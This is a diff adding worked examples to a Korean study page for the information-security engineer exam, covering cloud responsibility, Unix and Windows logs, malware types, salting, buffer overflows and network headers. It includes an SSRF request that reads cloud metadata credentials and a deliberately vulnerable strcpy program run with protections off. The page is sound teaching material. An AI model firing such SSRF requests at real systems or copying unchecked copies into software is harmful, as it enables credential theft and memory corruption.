@@ -9,9 +9,10 @@
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link rel="stylesheet" href="https://cdn.jsdelivr.net/gh/orioncactus/pretendard@v1.3.9/dist/web/variable/pretendardvariable-dynamic-subset.min.css">
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&display=swap">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Hahmlet:wght@500..700&family=JetBrains+Mono:wght@400;600&display=swap">
 <link rel="stylesheet" href="../../frame/strip.css">
 <link rel="stylesheet" href="../../frame/cert.css">
+<link rel="stylesheet" href="../../frame/notes.css">
 </head>
 <body>
 
@@ -47,13 +48,41 @@
 <section id="k1">
 <h2>시스템과 운영체제</h2>
 <p class="where">출제기준 1과목 시스템보안, 정보 시스템의 범위 및 이해(단말 및 서버, 운영체제, 시스템 정보)</p>
+<p class="gist">시스템보안은 <b>어떤 파일과 로그가 무엇을 남기는지</b>를 연결하는 과목이에요. 유닉스는 passwd와 shadow와 wtmp, 윈도우는 SID와 이벤트 ID, 클라우드는 누가 어느 층까지 책임지는지가 바탕이에요.</p>
+
 <h3>시스템 유형과 클라우드</h3>
 <ul>
 <li>서버에는 DB, DNS, 메일, WEB/WAS, 파일 서버, 보안 제품이 있고 단말에는 PC, 모바일, 프린터, IoT가 있어요.</li>
-<li>클라우드는 IaaS(가상 서버를 빌려요), PaaS(실행 환경을 빌려요), SaaS(완성된 앱을 빌려요)로 나눠요. 공급자와 고객이 책임을 나누는 공유 책임 모델에서 IaaS는 OS 이상을 고객이 지켜요. PaaS는 앱과 데이터, SaaS는 데이터와 접근 권한이 고객 몫이에요.</li>
+<li>클라우드는 IaaS(가상 서버를 빌려요), PaaS(실행 환경을 빌려요), SaaS(완성된 앱을 빌려요)로 나눠요. 공급자와 고객이 책임을 나누는 공유 책임 모델은 아래 표로 봐요.</li>
 <li>컨테이너는 호스트 커널을 공유하는 프로세스 격리이고 가상 머신은 게스트 OS를 따로 둬요. 격리는 가상 머신이 더 강해요.</li>
-<li>클라우드 인스턴스의 메타데이터 서비스는 <code>169.254.169.254</code>에서 인스턴스 설정과 임시 자격 증명을 줘요. SSRF 공격의 단골 목표예요.</li>
+<li>클라우드 인스턴스의 메타데이터 서비스는 <code>169.254.169.254</code>에서 인스턴스 설정과 임시 자격 증명을 줘요. SSRF 공격이 노리는 주소예요.</li>
 </ul>
+<p class="tip">공유 책임 문제는 "OS 패치는 누구 몫인가"로 바꿔 읽어요. IaaS는 고객, PaaS와 SaaS는 공급자예요.</p>
+<figure class="ex">
+<figcaption>클라우드 유형별 공유 책임</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>층</th><th>IaaS</th><th>PaaS</th><th>SaaS</th></tr></thead>
+<tbody>
+<tr><th>데이터, 접근 권한</th><td class="hit">고객</td><td class="hit">고객</td><td class="hit">고객</td></tr>
+<tr><th>애플리케이션</th><td class="hit">고객</td><td class="hit">고객</td><td>공급자</td></tr>
+<tr><th>실행 환경(런타임)</th><td class="hit">고객</td><td>공급자</td><td>공급자</td></tr>
+<tr><th>운영체제</th><td class="hit">고객</td><td>공급자</td><td>공급자</td></tr>
+<tr><th>가상화, 서버, 네트워크 장비</th><td>공급자</td><td>공급자</td><td>공급자</td></tr>
+</tbody></table></div>
+<p>파란 칸이 고객이 지키는 부분이에요. IaaS의 가상 서버에서는 운영체제 패치, 방화벽 설정, 계정 관리까지 고객 일이에요. 같은 서버에 보안 사고가 나도 SaaS에서는 앱 자체의 취약점은 공급자가 고치고 고객은 누가 어떤 데이터를 볼 수 있는지만 정해요. 어느 모델에서도 데이터와 접근 권한은 고객 몫이라서 제일 위 줄은 모두 고객이에요.</p>
+</figure>
+<figure class="ex">
+<figcaption>SSRF로 클라우드 인스턴스의 임시 자격 증명 읽기</figcaption>
+<pre class="run" data-tool="공격자가 보낸 요청">GET /preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/web-role HTTP/1.1
+Host: shop.example.com</pre>
+<pre class="run" data-tool="서버가 대신 받아서 돌려준 응답">{
+  "AccessKeyId": "ASIA...",
+  "SecretAccessKey": "wJalr...",
+  "Token": "IQoJb3...",
+  "Expiration": "2026-12-10T21:15:00Z"
+}</pre>
+<p>서비스가 사용자가 준 URL을 서버에서 대신 가져오는 기능이면 주소 자리에 <code>169.254.169.254</code>를 넣을 수 있어요. 인터넷에서는 닿지 않는 이 주소가 인스턴스 안에서는 메타데이터 서비스라서 임시 자격 증명이 새어요. 막는 방법은 사용자가 준 URL의 도착지를 허용 목록으로 제한하고 내부 주소와 링크 로컬 주소를 차단하는 거예요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
 
 <h3>Unix와 Linux</h3>
 <div class="tbl"><table>
@@ -67,10 +96,51 @@
 <tr><th>PAM</th><td>인증을 모듈로 꾸미는 구조. <code>/etc/pam.d</code>. 실패 횟수 제한(faillock)과 비밀번호 복잡도를 여기서 설정해요</td></tr>
 <tr><th>TCP Wrapper</th><td><code>/etc/hosts.allow</code>, <code>/etc/hosts.deny</code>로 접속 IP를 제한해요. allow를 먼저 보고 deny를 봐요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>해시 접두사로 알고리즘 알아보기</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>openssl passwd -6 -salt Ab12Cd34 'P@ssw0rd' | cut -c1-30</kbd>
+<samp>$6$Ab12Cd34$Ds6rRLHVoiPxhJOz47</samp>
+$ <kbd>openssl passwd -5 -salt Ab12Cd34 'P@ssw0rd' | cut -c1-30</kbd>
+<samp>$5$Ab12Cd34$5VkEMokN6iasLLYC3C</samp>
+$ <kbd>openssl passwd -1 -salt Ab12Cd34 'P@ssw0rd'</kbd>
+<samp>$1$Ab12Cd34$92ezT3x08nuR1Lwkc6NNO.</samp></pre>
+<p>같은 비밀번호와 같은 솔트로 해도 맨 앞 <code>$숫자$</code>가 알고리즘을 알려 줘요. <code>$1$</code>은 MD5, <code>$5$</code>는 SHA-256, <code>$6$</code>은 SHA-512예요. 두 번째 <code>$</code>와 세 번째 <code>$</code> 사이가 솔트(Ab12Cd34)이고 그 뒤가 해시값이에요. 이 줄이 /etc/shadow의 두 번째 칸에 들어가요. /etc/passwd의 두 번째 칸에는 <code>x</code>만 있어서 누구나 읽을 수 있는 passwd에서는 해시를 볼 수 없어요.</p>
+</figure>
 <ul>
 <li>SetUID 파일은 권한 상승 통로가 되어서 정기적으로 찾아요. <code>find / -perm -4000 -type f</code></li>
 <li>기본 점검 항목은 불필요한 서비스 끄기, root 원격 로그인 막기, su 사용 그룹 제한이에요.</li>
 </ul>
+<figure class="ex">
+<figcaption>SetUID 파일을 점검하기</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>find /usr/bin -perm -4000 -type f 2&gt;/dev/null | sort | head -4</kbd>
+<samp>/usr/bin/chfn
+/usr/bin/chsh
+/usr/bin/fusermount3
+/usr/bin/gpasswd</samp>
+$ <kbd>ls -l /usr/bin/passwd | cut -c1-10</kbd>
+<samp>-rwsr-xr-x</samp></pre>
+<!-- 확인: Ubuntu 24.04에서 실제로 돌린 결과예요. -->
+<p>소유자 칸의 <code>s</code>가 SetUID예요. <code>passwd</code>는 일반 사용자가 실행해도 root 권한으로 /etc/shadow를 고쳐야 해서 정당한 SetUID예요. 점검할 때는 이 목록을 평소 기준과 비교하고 낯선 파일이 생겼거나 편집기 같은 프로그램에 SetUID가 켜져 있으면 의심해요. SetUID 프로그램에 취약점이 있으면 공격자가 root 권한을 얻는 통로가 돼요.</p>
+</figure>
+<figure class="ex">
+<figcaption>로그인 기록은 파일마다 다른 것을 담아요</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>who</kbd>
+<samp>kim   pts/0   2026-12-10 09:01 (192.168.0.30)</samp>
+$ <kbd>last -n 2</kbd>
+<samp>kim   pts/0   192.168.0.30  Thu Dec 10 09:01   still logged in
+lee   pts/1   192.168.0.31  Wed Dec  9 17:40 - 18:22  (00:42)</samp>
+# <kbd>lastb -n 2</kbd>
+<samp>root  ssh:notty  203.0.113.7  Thu Dec 10 03:12 - 03:12  (00:00)
+admin ssh:notty  203.0.113.7  Thu Dec 10 03:12 - 03:12  (00:00)</samp></pre>
+<div class="tbl"><table>
+<thead><tr><th>명령</th><th>읽는 파일</th><th>담긴 것</th></tr></thead>
+<tbody>
+<tr><td><code>who</code></td><td class="hit">utmp</td><td>지금 로그인한 사용자</td></tr>
+<tr><td><code>last</code></td><td class="hit">wtmp</td><td>로그인과 로그아웃 이력</td></tr>
+<tr><td><code>lastb</code></td><td class="hit">btmp</td><td>로그인 실패 기록</td></tr>
+</tbody></table></div>
+<p>새벽 3시에 root와 admin으로 실패가 이어지면 무차별 대입 시도예요. wtmp와 btmp는 이진 파일이라 cat으로 열지 않고 이 명령으로 읽어요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
 
 <h3>Windows</h3>
 <ul>
@@ -79,6 +149,18 @@
 <li>보안 이벤트 ID는 4624(로그온 성공), 4625(로그온 실패), 4720(계정 생성), 1102(감사 로그 삭제)예요.</li>
 <li>UAC는 관리자 권한이 필요한 작업에서 승인을 한 번 더 물어요. NTFS는 ACL로 파일 권한을 관리해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>이벤트 ID로 침입 순서 읽기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>시각</th><th>이벤트 ID</th><th>뜻</th><th>대상 계정</th></tr></thead>
+<tbody>
+<tr><td>03:12:01 ~ 03:14:40</td><td class="hit">4625</td><td>로그온 실패 (수백 건)</td><td>Administrator</td></tr>
+<tr><td>03:14:52</td><td class="hit">4624</td><td>로그온 성공</td><td>Administrator</td></tr>
+<tr><td>03:20:10</td><td class="hit">4720</td><td>사용자 계정 생성</td><td>svc_backup2</td></tr>
+<tr><td>03:31:05</td><td class="hit">1102</td><td>감사 로그 삭제</td><td>Administrator</td></tr>
+</tbody></table></div>
+<p>같은 계정에 실패가 몰리다가 성공 하나가 나왔으니 무차별 대입이 통했어요. 곧바로 계정을 만든 건 다시 들어올 문을 만든 거고 1102는 흔적 지우기예요. 네 ID를 순서대로 외우면 이런 흐름이 한 번에 읽혀요. 기본 공유 <code>C$</code>, <code>ADMIN$</code>, <code>IPC$</code>는 관리용이라 불필요하면 끄거나 접근을 제한해요.</p><!-- 확인: 손으로 만든 상황이에요. -->
+</figure>
 
 <h3>모바일</h3>
 <ul>
@@ -98,6 +180,8 @@
 <section id="k2">
 <h2>시스템 위협, 공격, 대응, 도구</h2>
 <p class="where">출제기준 1과목 시스템보안, 시스템 보안위협 및 공격기법, 예방과 대응, 분석 도구, 보안 솔루션</p>
+<p class="gist">공격 이름은 <b>증상과 원리</b>로 짝을 지어 외워요. 버퍼보다 큰 입력이 반환 주소를 덮는 것이 <b>버퍼 오버플로</b>이고 카나리, ASLR, DEP가 서로 다른 지점을 막아요.</p>
+
 <h3>위협과 공격</h3>
 <ul>
 <li>관리적 위협은 보안 설정 오류, 과도한 권한, 내부자 위협이에요. 기술적 위협은 도청, 정보 유출, 위변조, 비인가 접근이에요. 클라우드와 컨테이너에서는 구성 오류(misconfiguration)와 과도한 권한이 대표적이에요.</li>
@@ -105,6 +189,42 @@
 <li>악성코드: 바이러스는 숙주 파일이 필요해요. 웜은 스스로 퍼져요. 트로이목마는 정상으로 위장해요. 랜섬웨어는 파일을 암호화해 돈을 요구해요. 루트킷은 존재를 숨겨요. 논리 폭탄은 조건이 맞으면 터져요.</li>
 <li>비밀번호 공격은 사전 공격, 무차별 대입, 레인보우 테이블이에요. 솔트(salt)가 레인보우 테이블을 무력하게 해요. 이미 유출된 계정을 다른 사이트에 넣어 보는 공격이 크리덴셜 스터핑이에요.</li>
 </ul>
+<figure class="ex">
+<figcaption>증상으로 악성코드 유형 고르기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>증상</th><th>유형</th><th>가르는 낱말</th></tr></thead>
+<tbody>
+<tr><td>실행하자 문서 파일 전부에 .locked가 붙고 돈을 요구한다</td><td class="hit">랜섬웨어</td><td>암호화, 금전 요구</td></tr>
+<tr><td>메일 첨부 하나를 열었더니 같은 망의 PC 수십 대가 몇 분 만에 같은 증상을 보인다</td><td class="hit">웜</td><td>스스로 전파</td></tr>
+<tr><td>무료 사진 편집기를 깔았더니 몰래 키 입력을 외부로 보낸다</td><td class="hit">트로이목마</td><td>정상 프로그램으로 위장</td></tr>
+<tr><td>실행 파일에 코드가 덧붙어 그 파일을 실행할 때마다 퍼진다</td><td class="hit">바이러스</td><td>숙주 파일 필요</td></tr>
+<tr><td>프로세스 목록과 파일 목록에서 침입자의 흔적만 안 보인다</td><td class="hit">루트킷</td><td>존재를 숨김</td></tr>
+<tr><td>퇴사한 개발자가 심어 둔 코드가 특정 날짜에 데이터를 지운다</td><td class="hit">논리 폭탄</td><td>조건이 맞으면 작동</td></tr>
+</tbody></table></div>
+<p>보기에서는 증상 속의 동사를 봐요. "스스로 퍼진다"는 웜이고 "다른 파일에 붙는다"는 바이러스예요. 사회공학도 비슷해서 이메일이면 피싱, 문자면 스미싱, 가짜 사이트로 유도하면 파밍이에요.</p>
+</figure>
+<figure class="ex">
+<figcaption>스미싱 문자와 링크 읽기</figcaption>
+<pre class="run" data-tool="받은 문자">[택배] 주소 불일치로 배송 보류. 확인: http://parcel-check.example.top/x9</pre>
+<p>링크가 택배사와 무관한 낯선 도메인 <code>example.top</code>으로 가서 의심해요. 누르면 가짜 로그인 화면이나 악성 앱 설치로 이어져요. 특정 사람의 이름을 넣어 정교하게 보내면 스피어 피싱이고 이런 공격을 오랜 기간 한 조직에 반복하면 APT예요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
+<figure class="ex">
+<figcaption>같은 비밀번호도 솔트가 다르면 다른 해시가 돼요</figcaption>
+<pre class="run" data-tool="Python">import hashlib
+pw = "password1"
+print("no salt  :", hashlib.sha256(pw.encode()).hexdigest()[:16])
+for salt in ("a8Xq", "Zt92"):
+    print("salt", salt, ":", hashlib.sha256((salt + pw).encode()).hexdigest()[:16])
+table = {hashlib.sha256(w.encode()).hexdigest(): w for w in ["123456", "password", "password1", "qwerty"]}
+print("lookup unsalted:", table.get(hashlib.sha256(b"password1").hexdigest()))
+print("lookup salted  :", table.get(hashlib.sha256(("a8Xq" + "password1").encode()).hexdigest()))
+<samp>no salt  : 0b14d501a594442a
+salt a8Xq : b49e59273275ae4a
+salt Zt92 : 10fdb6693b1a56e6
+lookup unsalted: password1
+lookup salted  : None</samp></pre>
+<p><code>table</code>은 흔한 비밀번호의 해시를 미리 계산해 둔 표예요. 레인보우 테이블이 이 방식이에요. 솔트가 없으면 유출된 해시를 표에서 바로 찾아서 password1이 나와요. 솔트를 붙이면 해시가 달라져서 표에 없어 못 찾아요. 같은 비밀번호를 쓰는 두 사용자도 솔트가 다르면 해시가 달라서 한 명을 풀어도 다른 한 명은 따로 풀어야 해요. 다른 사이트에서 유출된 계정을 그대로 넣어 보는 공격은 크리덴셜 스터핑이에요.</p>
+</figure>
 
 <h3>버퍼 오버플로</h3>
 <ul>
@@ -112,6 +232,37 @@
 <li>위험한 함수는 <code>strcpy</code>, <code>strcat</code>, <code>gets</code>, <code>sprintf</code>, <code>scanf</code>예요. 대신 <code>strncpy</code>, <code>strncat</code>, <code>fgets</code>, <code>snprintf</code>처럼 길이를 받는 함수를 써요.</li>
 <li>대응 기술은 스택 카나리(반환 주소 앞에 검사 값을 둬요), ASLR(주소를 무작위로 배치), DEP 또는 NX(데이터 영역에서 코드 실행 금지)예요.</li>
 </ul>
+<figure class="ex">
+<figcaption>8바이트 버퍼에 긴 입력을 복사해 보기</figcaption>
+<pre class="run" data-tool="C">#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+int main(int argc, char **argv) {
+    char buf[8];
+    strcpy(buf, argv[1]);          <span class="c">// 길이를 검사하지 않아요</span>
+    printf("copied: %s\n", buf);
+    return 0;
+}</pre>
+<pre class="run" data-tool="터미널">$ <kbd>gcc -O0 -U_FORTIFY_SOURCE -fno-stack-protector -o v_plain vuln.c</kbd>
+$ <kbd>./v_plain AAAA</kbd>
+<samp>copied: AAAA</samp>
+$ <kbd>./v_plain AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</kbd>
+<samp>copied: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+Segmentation fault (core dumped)</samp>
+$ <kbd>gcc -O0 -U_FORTIFY_SOURCE -fstack-protector-all -o v_canary vuln.c</kbd>
+$ <kbd>./v_canary AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</kbd>
+<samp>copied: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+*** stack smashing detected ***: terminated
+Aborted (core dumped)</samp></pre>
+<p>버퍼는 8바이트인데 56글자를 넣어서 buf 뒤의 저장된 값과 반환 주소가 A(0x41)로 덮였어요. 보호가 없으면 함수가 돌아갈 때 존재하지 않는 주소 0x4141414141414141로 점프하려다 세그멘테이션 오류로 죽어요. 공격자는 이 자리에 자기 코드의 주소를 넣어요. 스택 카나리를 켜면 반환 주소 앞에 둔 검사 값이 먼저 깨져서 함수가 돌아가기 전에 "stack smashing detected"로 중단돼요.</p><!-- 확인: WSL의 Ubuntu 24.04에서 실제로 돌린 결과예요(비교하려고 gcc의 기본 보호를 일부러 껐어요). -->
+<p><code>strcpy</code> 대신 길이를 받는 <code>strncpy</code>를 쓰면 이 입력도 8바이트까지만 복사돼요.</p>
+</figure>
+<div class="tbl"><table>
+<thead><tr><th>방어</th><th>막는 지점</th></tr></thead>
+<tbody>
+<tr><th>스택 카나리</th><td>반환 주소가 덮이기 전에 검사 값이 깨지면 중단</td></tr>
+<tr><th>ASLR</th><td>스택과 라이브러리 주소를 매번 무작위로 배치해서 점프할 주소를 못 맞춤</td></tr>
+<tr><th>DEP 또는 NX</th><td>데이터 영역(스택)에서 코드 실행을 금지</td></tr>
+</tbody></table></div>
 
 <h3>대응 방법</h3>
 <ul>
@@ -129,6 +280,19 @@
 <tr><th>ScoutSuite</th><td>AWS, Azure, GCP 같은 클라우드 계정 설정을 감사하는 도구</td></tr>
 <tr><th>John the Ripper, hashcat</th><td>비밀번호 해시 크래킹. 점검 목적으로 약한 비밀번호를 찾아요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>nmap 결과 읽기</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>nmap -sS -sV -p 21,22,80,3306 192.168.0.10</kbd>
+<samp>Nmap scan report for 192.168.0.10
+Host is up (0.0010s latency).
+
+PORT     STATE    SERVICE VERSION
+21/tcp   closed   ftp
+22/tcp   open     ssh     OpenSSH 8.0 (protocol 2.0)
+80/tcp   open     http    Apache httpd 2.4.37
+3306/tcp filtered mysql</samp></pre>
+<p><code>-sS</code>는 SYN 스캔이고 <code>-sV</code>는 서비스 버전을 알아내요. <code>-p</code>로 포트를 지정해서 네 개만 봤어요. 상태는 세 가지예요. <b>open</b>은 서비스가 응답한 것이고 <b>closed</b>는 포트에 서비스가 없어서 RST가 돌아온 경우예요. <b>filtered</b>는 방화벽이 패킷을 버려서 아무 응답이 없는 경우예요. 3306은 DB가 떠 있을 수도 있지만 방화벽이 막고 있어서 확인할 수 없어요. 공격자는 버전(Apache 2.4.37)을 보고 그 버전의 알려진 취약점을 찾아요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
 
 <h3>보안 솔루션</h3>
 <ul>
@@ -150,6 +314,8 @@
 <section id="k3">
 <h2>네트워크 일반</h2>
 <p class="where">출제기준 2과목 네트워크보안, 네트워크 일반(네트워크 개념 이해, 네트워크의 활용)</p>
+<p class="gist">헤더 문제는 <b>바이트 위치와 단위</b>를 정확히 아는 사람이 풀어요. IPv4 헤더는 20바이트이고 길이 칸(IHL)은 4바이트 단위라서 5가 들어 있으면 20바이트예요.</p>
+
 <h3>계층과 헤더</h3>
 <ul>
 <li>OSI 7계층은 물리, 데이터링크, 네트워크, 전송, 세션, 표현, 응용이고 TCP/IP는 링크, 인터넷, 전송, 응용 4계층이에요. 캡슐화하면 PDU가 데이터, 세그먼트, 패킷, 프레임, 비트로 바뀌어요.</li>
@@ -158,6 +324,43 @@
 <li>TCP 연결은 SYN, SYN+ACK, ACK로 맺고 FIN과 ACK로 끝내요. 종료 뒤에 TIME_WAIT 상태가 남아요.</li>
 <li>ICMP type: 0 echo reply, 3 도달 불가, 5 redirect, 8 echo request, 11 시간 초과.</li>
 </ul>
+<figure class="ex">
+<figcaption>IPv4 헤더 20바이트를 16진수로 읽기</figcaption>
+<pre class="run" data-tool="헤더 20바이트">4500 003c 1c46 4000 4006 21be c0a8 0005 cb00 710a</pre>
+<div class="tbl"><table>
+<thead><tr><th>바이트</th><th>필드</th><th>16진수</th><th>10진수와 뜻</th></tr></thead>
+<tbody>
+<tr><td>0</td><td>버전, IHL</td><td class="hit">45</td><td>버전 4, IHL 5 (5 × 4 = 20바이트)</td></tr>
+<tr><td>1</td><td>서비스 유형</td><td>00</td><td>0</td></tr>
+<tr><td>2-3</td><td>전체 길이</td><td>003c</td><td>60바이트</td></tr>
+<tr><td>4-5</td><td>식별자</td><td>1c46</td><td>7238</td></tr>
+<tr><td>6-7</td><td>플래그, 단편 오프셋</td><td class="hit">4000</td><td>DF(분할 금지) 켜짐, 오프셋 0</td></tr>
+<tr><td>8</td><td>TTL</td><td>40</td><td>64</td></tr>
+<tr><td>9</td><td>프로토콜</td><td class="hit">06</td><td>6 = TCP</td></tr>
+<tr><td>10-11</td><td>체크섬</td><td>21be</td><td>헤더 검사 값</td></tr>
+<tr><td>12-15</td><td>출발지</td><td>c0a8 0005</td><td>192.168.0.5</td></tr>
+<tr><td>16-19</td><td>목적지</td><td>cb00 710a</td><td>203.0.113.10</td></tr>
+</tbody></table></div>
+
+<!-- 확인: 이 20바이트를 Python으로 직접 만들어서 계산한 값이에요. -->
+<p>첫 바이트 <code>45</code>의 4는 버전이고 5는 IHL이라서 5 × 4 = 20바이트가 헤더 길이예요. 프로토콜 칸 6이 TCP이고 ICMP는 1, UDP는 17이에요. 플래그 칸 <code>4000</code>은 이진수로 0100 0000 0000 0000이에요. 맨 위 세 비트 010에서 가운데 비트가 DF(분할 금지)이고 MF(조각이 더 있음)는 <code>2000</code> 자리예요. 헤더 전체를 16비트씩 더해서 보수를 취하면 정상 헤더는 0이 나와요.</p>
+</figure>
+
+<figure class="ex">
+<figcaption>TCP 플래그 비트와 연결 과정</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>이름</th><th>플래그 값</th><th>이진수</th><th>언제 보나</th></tr></thead>
+<tbody>
+<tr><td>SYN</td><td class="hit">0x02</td><td>000010</td><td>연결 요청(3-way의 첫 번째)</td></tr>
+<tr><td>SYN+ACK</td><td class="hit">0x12</td><td>010010</td><td>요청 수락(두 번째)</td></tr>
+<tr><td>ACK</td><td>0x10</td><td>010000</td><td>확인(세 번째)과 평소 데이터 전송</td></tr>
+<tr><td>FIN+ACK</td><td>0x11</td><td>010001</td><td>연결 종료</td></tr>
+<tr><td>RST</td><td>0x04</td><td>000100</td><td>연결 거부나 강제 끊기</td></tr>
+<tr><td>NULL</td><td>0x00</td><td>000000</td><td>NULL 스캔(플래그 없음)</td></tr>
+<tr><td>FIN+PSH+URG</td><td>0x29</td><td>101001</td><td>Xmas 스캔</td></tr>
+</tbody></table></div>
+<p>비트 여섯 개가 URG, ACK, PSH, RST, SYN, FIN 순서예요. 오른쪽 끝이 FIN이고 그 왼쪽이 SYN이라서 SYN은 000010이에요. 두 개를 같이 켜면 더해져서 SYN+ACK는 000010과 010000을 합친 010010(0x12)이에요. 정상적인 연결에서는 SYN과 FIN이 한 패킷에 같이 오지 않으므로 이런 조합이나 아무 플래그도 없는 패킷은 스캔을 의심해요.</p>
+</figure>
 
 <h3>주소</h3>
 <ul>
@@ -166,6 +369,27 @@
 <li>서브넷은 호스트 수가 <code>2<sup>호스트 비트</sup> - 2</code>예요. /26이면 62개, /27이면 30개예요. VLSM은 서브넷마다 마스크를 다르게 쓰고 CIDR은 접두사로 주소를 묶어요.</li>
 <li>브로드캐스트는 같은 네트워크 전체, 멀티캐스트는 가입한 그룹(IPv4 224.0.0.0/4, IPv6 ff00::/8), 유니캐스트는 하나예요. IPv6에는 브로드캐스트가 없어요.</li>
 </ul>
+<p class="tip">서브넷 문제는 필요한 호스트 수에 2를 더해서 2의 거듭제곱으로 올려요. 50대는 52이므로 64(/26), 25대는 27이므로 32(/27)예요.</p>
+<figure class="ex">
+<figcaption>192.168.10.0/24를 호스트 50, 25, 10대로 나누기(VLSM)</figcaption>
+<ol class="steps">
+<li>가장 큰 요구부터 맞춰요. 50 + 2 = 52이고 2<sup>6</sup> = 64이므로 /26이에요. 192.168.10.0/26(호스트 .1 ~ .62, 브로드캐스트 .63)</li>
+<li>다음 주소 .64부터 25 + 2 = 27이고 2<sup>5</sup> = 32이므로 /27이에요. 192.168.10.64/27(호스트 .65 ~ .94, 브로드캐스트 .95)</li>
+<li>다음 주소 .96부터 10 + 2 = 12이고 2<sup>4</sup> = 16이므로 /28이에요. 192.168.10.96/28(호스트 .97 ~ .110, 브로드캐스트 .111)</li>
+</ol>
+<!-- 확인: Python ipaddress로 맞춤 -->
+<p>서브넷마다 마스크가 다른 이 방식이 VLSM이고 큰 요구를 앞에 놓아야 블록 경계가 맞아떨어져요.</p>
+</figure>
+<figure class="ex">
+<figcaption>NAT와 PAT 표 읽기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>내부 주소:포트</th><th>변환된 공인 주소:포트</th><th>목적지</th></tr></thead>
+<tbody>
+<tr><td>192.168.0.5:50000</td><td class="hit">203.0.113.1:61001</td><td>198.51.100.8:443</td></tr>
+<tr><td>192.168.0.6:50000</td><td class="hit">203.0.113.1:61002</td><td>198.51.100.8:443</td></tr>
+</tbody></table></div>
+<p>두 PC가 같은 출발 포트를 써도 공인 주소 하나에 포트만 달리 붙여서 구별해요. 포트까지 바꾸는 이 방식이 PAT예요. 응답이 203.0.113.1:61002로 오면 라우터가 표를 보고 192.168.0.6:50000으로 돌려줘요. 밖에서는 내부 구조가 안 보이지만 이 표가 방화벽을 대신하지는 않아요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 
 <h3>장비와 서비스</h3>
 <div class="tbl"><table>
@@ -176,11 +400,32 @@
 <tr><th>라우터</th><td>3계층. IP로 경로를 정해요. 브로드캐스트를 막아요</td></tr>
 <tr><th>게이트웨이</th><td>서로 다른 프로토콜을 이어요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>traceroute는 TTL을 하나씩 올려요</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>traceroute -n 203.0.113.10</kbd>
+<samp>1  192.168.0.1     0.4 ms
+2  198.51.100.1    3.1 ms
+3  203.0.113.10    7.9 ms</samp></pre>
+<ol class="steps">
+<li>TTL을 1로 보내면 첫 라우터(192.168.0.1)가 TTL을 0으로 만들고 패킷을 버리며 ICMP 시간 초과(type 11)를 돌려줘요.</li>
+<li>TTL을 2로 보내면 둘째 라우터(198.51.100.1)에서 같은 일이 벌어져요.</li>
+<li>TTL 3이면 목적지에 닿아서 응답이 와요.</li>
+</ol>
+<p>ICMP type은 0 echo reply, 3 도달 불가, 5 redirect, 8 echo request, 11 시간 초과예요. Windows의 명령은 <code>tracert</code>예요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
 <ul>
 <li>NetBIOS는 UDP 137(이름), UDP 138(데이터그램), TCP 139(세션)이고 SMB는 TCP 445예요. SMB가 Windows 파일과 프린터 공유의 기본 프로토콜이에요. P2P는 서버 없이 단말끼리 직접 주고받아서 악성코드와 정보 유출 통로가 되기 쉬워요.</li>
 <li>무선 LAN은 WEP(RC4, 깨짐), WPA(TKIP), WPA2(AES-CCMP), WPA3(SAE로 오프라인 사전 공격을 막음) 순으로 강해졌어요. 무선 보안은 SSID 숨김보다 암호화가 중요해요.</li>
 <li>도구: <code>ping</code>, <code>arp -a</code>, <code>traceroute</code>(Windows는 <code>tracert</code>), <code>netstat -an</code>, <code>tcpdump</code>, Wireshark. tcpdump 필터 예는 <code>tcpdump -nn -i eth0 tcp port 80</code>이에요.</li>
 </ul>
+<figure class="ex">
+<figcaption>tcpdump 필터로 원하는 패킷만 보기</figcaption>
+<pre class="run" data-tool="터미널(root)"># <kbd>tcpdump -nn -i eth0 tcp port 80 and host 203.0.113.10</kbd>
+<samp>14:02:11.201 IP 192.168.0.5.50122 &gt; 203.0.113.10.80: Flags [S], seq 1000, win 64240, length 0
+14:02:11.208 IP 203.0.113.10.80 &gt; 192.168.0.5.50122: Flags [S.], seq 5000, ack 1001, win 65160, length 0
+14:02:11.208 IP 192.168.0.5.50122 &gt; 203.0.113.10.80: Flags [.], ack 5001, win 502, length 0</samp></pre>
+<p><code>-nn</code>은 이름과 포트 변환을 끄고 <code>tcp port 80 and host ...</code>는 조건에 맞는 패킷만 잡아요. 세 줄이 앞에서 본 SYN, SYN+ACK, ACK예요. <code>[S.]</code>의 점이 ACK를 뜻해요. 네트워크 카드를 무차별 모드로 두면 남의 패킷도 보이고 이것이 스니핑이에요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>IHL 값 5는 4바이트 단위로 5개라서 5 × 4 = 20바이트예요.</li>
@@ -195,6 +440,8 @@
 <section id="k4">
 <h2>네트워크 공격과 보안 기술</h2>
